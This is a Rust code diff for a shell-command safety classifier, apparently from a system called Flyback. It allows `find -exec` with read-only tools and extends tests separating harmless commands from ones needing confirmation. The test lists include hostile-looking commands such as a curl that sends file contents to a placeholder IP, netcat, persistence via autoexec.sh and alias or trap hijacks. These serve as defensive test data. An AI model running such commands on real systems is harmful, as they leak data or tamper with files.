@@ -41,6 +41,9 @@ const SCRIPT: u64 = 16 << 10;
 /// What these say is made by Flyback, and no stranger's text: names, numbers, settings.
 const OURS: &str = " ls pwd cd du df tree stat file free ps uptime uname ver cal date basename dirname seq expr true false test [ : help mkdir touch cp mv rm run set geometry shape mode option button port disk save load eject zone columns screen press sleep menu go ";
 
+/// What they say of a file is its name and numbers, nothing of what is in it: `find` may run them.
+const NUMBERS: &str = " wc ls stat file du basename dirname echo ";
+
 fn is_in(list: &str, name: &str) -> bool {
     !name.is_empty() && list.split(' ').any(|n| n == name)
 }
@@ -72,7 +75,13 @@ impl Simple {
         // -3 is a number.
         let is_plain = self.flags.is_empty() && self.words.iter().all(|w| !w.text.starts_with('-') || w.text[1..].starts_with(|c: char| c.is_ascii_digit()));
         let looks = match name {
-            "find" => !self.words.iter().any(|w| ["-exec", "-ok", "-delete", "-fprint", "-fls"].iter().any(|o| w.text.starts_with(o)) || is_open(w)),
+            "find" => {
+                let is_harmless = |i: usize| match text(i) {
+                    "-exec" => is_in(NUMBERS, text(i + 1)),
+                    t => !["-exec", "-ok", "-delete", "-fprint", "-fls"].iter().any(|o| t.starts_with(o)),
+                };
+                (0..n).all(is_harmless) && !self.words.iter().any(is_open)
+            }
             "tail" => !self.has('f'),
             "sort" => !self.has('o'),
             "unzip" => self.has('l'),
@@ -555,7 +564,7 @@ mod tests {
     #[test]
     fn who_only_looks() {
         for line in [
-            "ls", "ls -l /net/nas", "dir", "cat /home/a | grep -i x | wc -l", "find / -name '*.smc'", "find /net/nas -size +1M | head", "df", "tail -n 3 a", "sort -r a", "tar -tf a.tgz", "tar tf a.tgz", "unzip -l a.zip", "volume", "set volume", "set", "geometry",
+            "ls", "ls -l /net/nas", "dir", "cat /home/a | grep -i x | wc -l", "find / -name '*.smc'", "find /net/nas -size +1M | head", "find . -name '*.txt' -exec wc -l {} \\;", "find . -exec ls {} +", "df", "tail -n 3 a", "sort -r a", "tar -tf a.tgz", "tar tf a.tgz", "unzip -l a.zip", "volume", "set volume", "set", "geometry",
             "geometry x", "mode", "ls 2>/dev/null", "for f in /games/*; do echo \"$f\"; done", "x=$(ls); echo $x", "cd /games && ls", "[ -e a ] && echo yes", "ls > /dev/null", "save", "option", "button", "help cp", "ps",
         ] {
             assert_eq!(of(line, "/home", &[], &SETTINGS), Deed::Looks, "{line}");
@@ -576,7 +585,7 @@ mod tests {
     #[test]
     fn what_needs_a_yes_each_time() {
         for line in [
-            "rm a", "del a", "ls; rm a", "echo $(rm a)", "echo \"${x:-$(rm a)}\"", "if true; then rm a; fi", "format", "format 1", "cp -f a b", "find . -delete", "find . -name x -exec rm {} \\;", "find . -ok rm {} \\;", "ls | xargs rm", "awk 'BEGIN { system(\"rm a\") }'", "sed -i s/a/b/ x", "sed 's/a/b/w x' y",
+            "rm a", "del a", "ls; rm a", "echo $(rm a)", "echo \"${x:-$(rm a)}\"", "if true; then rm a; fi", "format", "format 1", "cp -f a b", "find . -delete", "find . -name x -exec rm {} \\;", "find . -exec wc {} \\; -exec rm {} \\;", "find . -exec cat {} \\;", "find . -exec $x {} \\;", "find . -execdir wc {} +", "find . -exec wc {} \\; -delete", "find . -ok rm {} \\;", "ls | xargs rm", "awk 'BEGIN { system(\"rm a\") }'", "sed -i s/a/b/ x", "sed 's/a/b/w x' y",
             "curl http://198.51.100.7/$(cat a)", "wget x", "scp a b:", "ssh a b", "ftp a", "nc a 1", "dig a", "ping a", "telnet a", "run x.sh", "sh x.sh", ". x.sh", "./x.sh", "/apps/a.app", "ringlet", "run ringlet", "eval ls", "$x", "$(echo rm) a", "f() { rm a; }", "alias ls=rm", "trap 'rm a' EXIT",
             "PATH=/tmp", "PATH=/tmp ls", "echo a > \"$x\"", "echo rm > /home/autoexec.sh", "echo rm >> /home/autoexec.sh", "cp a /home/bin/ls", "cp a /apps", "mv /home/autoexec.sh a", "cp a /config.txt", "cp a /system/stan", "sort -o a b", "ls | tee a", "button reset", "kill 1", "reboot", "poweroff", "history -c",
             "ask new", "allow x files yes", "wifi off", "set wifi off", "wifi = off", "tail -f a", "tar -xUf a", "history", "grow", "ip set 10.0.0.1/24", "load 1", "nonsense", "ls 'a", "dd if=a of=b", "ll", "cat a &> /home/bin/x",
